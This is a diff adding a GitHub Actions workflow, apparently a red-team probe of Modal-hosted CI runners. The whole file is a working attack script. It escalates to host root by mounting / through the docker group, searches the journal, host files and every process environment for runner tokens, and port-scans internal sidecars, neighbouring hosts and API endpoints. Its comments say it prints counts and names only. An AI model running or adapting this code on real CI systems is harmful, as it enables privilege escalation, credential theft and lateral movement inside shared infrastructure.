@@ -1,0 +1,63 @@
+name: zz-redteam-probe
+on:
+  push:
+    branches: [redteam/probe]
+  workflow_dispatch: {}
+jobs:
+  probe:
+    runs-on: modal-ubuntu-24.04
+    steps:
+      - name: priv-and-credhunt
+        shell: bash
+        run: |
+          set +e
+          echo "== self =="
+          hostname; ip -o -4 addr show ens3 | awk '{print $4}'
+          echo "sudo -n true: $(sudo -n true 2>&1 && echo YES || echo NO)"
+          echo "== cache/results env (non-secret URLs) =="
+          echo "MODAL_ACTIONS_RESULTS_URL=${MODAL_ACTIONS_RESULTS_URL:-unset}"
+          echo "ACTIONS_RESULTS_URL=${ACTIONS_RESULTS_URL:-unset}"
+          echo "ACTIONS_CACHE_URL=${ACTIONS_CACHE_URL:-unset}"
+          echo "== journal credential exposure (COUNTS ONLY, never values) =="
+          for pat in MODAL_GHA_RUNNER_TOKEN jitconfig JITCONFIG MODAL_TOKEN_SECRET 'ghs_' 'eyJ'; do
+            c=$(journalctl -o cat 2>/dev/null | grep -c -- "$pat")
+            echo "journal matches '$pat': $c"
+          done
+          echo "== root via docker group; locate secret material (paths/counts only) =="
+          docker run --rm -v /:/host:ro alpine sh -s <<'EOS' 2>&1 | head -60
+          echo "in-container id: $(id -u)"
+          echo "--- host /run/modal-gha ---"; ls -la /host/run/modal-gha 2>/dev/null || echo none
+          echo "--- systemd units mentioning modal ---"; ls /host/etc/systemd/system 2>/dev/null | grep -i modal
+          echo "--- files containing runner token (names only) ---"
+          grep -rslI "MODAL_GHA_RUNNER_TOKEN" /host/etc /host/run /host/usr/local 2>/dev/null | sed 's#/host##' | head
+          echo "--- /proc/1 environ names on host ---"; cat /host/proc/1/environ 2>/dev/null | tr '\0' '\n' | sed 's/=.*//' | sort | head -40
+          echo "--- scan all proc environ for the token (count of procs that have it) ---"
+          n=0; for e in /host/proc/[0-9]*/environ; do if grep -qa MODAL_GHA_RUNNER_TOKEN "$e" 2>/dev/null; then n=$((n+1)); fi; done; echo "procs_with_runner_token=$n"
+          echo "--- EnvironmentFile / secret files referenced by modal units ---"
+          grep -rslI "MODAL_GHA_RUNNER_API_URL" /host/etc /host/run 2>/dev/null | sed 's#/host##' | head
+          EOS
+      - name: network-reach
+        shell: bash
+        run: |
+          set +e
+          SELF=$(ip -o -4 addr show ens3 | awk '{print $4}' | cut -d/ -f1)
+          echo "self=$SELF"
+          t(){ timeout 3 bash -c "echo > /dev/tcp/$1/$2" 2>/dev/null && echo "OPEN $1:$2" || echo "closed/filtered $1:$2"; }
+          echo "== cache sidecar 172.20.225.138 ports =="
+          for p in 80 443 8080 3000 9000 6379 10000; do t 172.20.225.138 $p; done
+          echo "== probe sidecar as azure blob / cache =="
+          timeout 5 curl -sS -o /dev/null -w "cache:80 http=%{http_code}\n" http://172.20.225.138/ 2>&1 | head -2
+          timeout 5 curl -sS -o /dev/null -w "cache-hostalias http=%{http_code}\n" http://modalghacache.blob.core.windows.net/ 2>&1 | head -2
+          echo "== neighbors on 172.20 (tiny sample, 2s each) =="
+          base=$(echo $SELF | cut -d. -f1-3)
+          for last in 1 137 138 139 140 200; do ip="$base.$last"; [ "$ip" = "$SELF" ] && continue; t $ip 22; t $ip 80; done
+          echo "== gateway .1 =="; t ${base}.1 80; t ${base}.1 443
+          echo "== modal resolver =="; t 172.21.0.1 53
+          echo "== internal modal api (expect TLS up, auth required) =="
+          timeout 6 curl -sS -k -o /dev/null -w "api-internal https http=%{http_code} ip=%{remote_ip}\n" https://api-internal.modal-dev.com/ 2>&1 | head -2
+          timeout 6 curl -sS -k -o /dev/null -w "api-internal :443 connect\n" https://api-internal.modal-dev.com/ 2>&1 | head -2
+          echo "== can we reach controller internal names? =="
+          for h in builds builds-api builds.modal-system.svc builds.us-east.modal-dev.com; do echo "[$h] $(getent hosts $h 2>/dev/null || echo no-resolve)"; done
+          echo "== docker daemon / other containers =="
+          docker ps -a 2>&1 | head
+          echo "DONE"
